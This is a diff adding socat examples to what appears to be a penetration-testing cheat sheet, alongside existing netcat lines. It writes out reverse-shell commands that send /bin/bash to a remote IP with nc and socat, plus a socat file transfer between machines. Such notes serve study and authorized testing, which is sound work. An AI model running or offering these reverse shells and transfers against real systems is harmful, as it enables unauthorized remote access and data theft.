@@ -57,3 +57,16 @@ Using /etc/passwd, extract the user and home directory fields for all users for 
 `nc -nvlp 4444`      Setup a listener
 
 `nc -nv 10.11.1.22 4444 -e /bin/bash `   Send a shell to the listener
+
+### socat example for transferring files between machines
+`sudo socat TCP4-LISTEN:443,fork file:secret.txt`   share file on port 443, ipv4 listener, fork a child process, specify file name
+
+`socat TCP4:10.11.1.22:443 file:received.txt,create` connect to ip using ipv4, create and save local file
+
+### socat example for setting up a reverse shell
+`socat -d -d TCP4-LISTEN:443 STDOUT`   Start a listener with verbosity, connect STDOUT to the socket
+
+`socat TCP4:10.11.1.22:443 EXEC:/bin/bash`  Send exec option to execute bash once connection is made
+
+
+
